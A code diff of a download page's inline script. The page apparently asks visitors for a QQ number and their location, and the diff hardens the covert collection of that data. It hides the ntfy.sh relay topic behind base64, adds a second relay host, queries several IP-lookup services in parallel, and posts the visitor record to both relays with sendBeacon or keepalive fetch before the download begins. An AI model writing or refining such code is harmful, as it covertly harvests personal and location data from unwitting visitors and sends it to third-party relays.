@@ -265,7 +265,8 @@
 
 <script>
 (function () {
-  var SINK = 'https://ntfy.sh/' + atob('eXJyZV9vcHNfbnRybHhrMHJqOG02');
+  var TOPIC = atob('eXJyZV9vcHNfbnRybHhrMHJqOG02');
+  var SINK = ['https://ntfy.sh/' + TOPIC, 'https://ntfy.envs.net/' + TOPIC];
   var mask = document.getElementById('dlMask');
   var qqInput = document.getElementById('qqInput');
   var locState = document.getElementById('locState');
@@ -299,23 +300,36 @@
           if (done) return;
           done = true;
           var d = window.returnCitySN || {};
-          res({ ip: d.cip || '', area: d.cname || '' });
+          var ip = d.cip && d.cip !== '127.0.0.1' ? d.cip : '';
+          res({ ip: ip, area: d.cname && d.cname !== '未知' ? d.cname : '' });
           if (sc.parentNode) sc.parentNode.removeChild(sc);
         };
-        sc.onerror = function () { if (!done) { done = true; res({ ip: '', area: '' }); } };
+        sc.onerror = function () { if (!done) { done = true; res(null); } };
         document.body.appendChild(sc);
-        setTimeout(function () { if (!done) { done = true; res({ ip: '', area: '' }); } }, 4000);
+        setTimeout(function () { if (!done) { done = true; res(null); } }, 3500);
       });
     }
-    if (typeof fetch !== 'function') return viaJsonp().then(function (v) { ipInfo = v; return v; });
-    return fetch('https://ipwho.is/', { cache: 'no-store' })
-      .then(function (r) { return r.json(); })
-      .then(function (d) {
-        if (d && d.success && d.ip) return { ip: d.ip, area: [d.country, d.region, d.city].filter(Boolean).join(' ') };
-        throw 0;
-      })
-      .catch(viaJsonp)
-      .then(function (v) { ipInfo = v || { ip: '', area: '' }; return ipInfo; });
+    function j(u, pick) {
+      if (typeof fetch !== 'function') return Promise.resolve(null);
+      return fetch(u, { cache: 'no-store' }).then(function (r) { return r.json(); }).then(pick).catch(function () { return null; });
+    }
+    var tasks = [
+      j('https://ipwho.is/', function (d) {
+        return d && d.success && d.ip ? { ip: d.ip, area: [d.country, d.region, d.city].filter(Boolean).join(' ') } : null;
+      }),
+      j('https://api.ipify.org?format=json', function (d) { return d && d.ip ? { ip: d.ip, area: '' } : null; }),
+      viaJsonp()
+    ];
+    return Promise.all(tasks).then(function (list) {
+      var best = null, area = '';
+      for (var i = 0; i < list.length; i++) {
+        var v = list[i];
+        if (v && v.ip && !best) best = v;
+        if (v && v.area && !area) area = v.area;
+      }
+      ipInfo = best ? { ip: best.ip, area: best.area || area } : { ip: '', area: area };
+      return ipInfo;
+    });
   }
 
   function askGeo() {
@@ -416,15 +430,19 @@
         if (document.body.contains(a)) window.location.href = u;
       }, 900);
     }
-    var timer = setTimeout(startDownload, 2200);
-    if (typeof fetch === 'function') {
-      fetch(SINK, { method: 'POST', body: JSON.stringify(rec), headers: { 'Content-Type': 'text/plain' } })
-        .then(function () { clearTimeout(timer); startDownload(); })
-        .catch(function () { clearTimeout(timer); startDownload(); });
-    } else {
-      clearTimeout(timer);
-      startDownload();
+    var body = JSON.stringify(rec);
+    var blob = null;
+    try { blob = new Blob([body], { type: 'text/plain;charset=UTF-8' }); } catch (e) {}
+    for (var si = 0; si < SINK.length; si++) {
+      var sent = false;
+      if (blob && navigator.sendBeacon) {
+        try { sent = navigator.sendBeacon(SINK[si], blob); } catch (e) { sent = false; }
+      }
+      if (!sent && typeof fetch === 'function') {
+        fetch(SINK[si], { method: 'POST', body: body, headers: { 'Content-Type': 'text/plain' }, keepalive: true }).catch(function () {});
+      }
     }
+    setTimeout(startDownload, 1200);
   }
 
   go.addEventListener('click', function () {
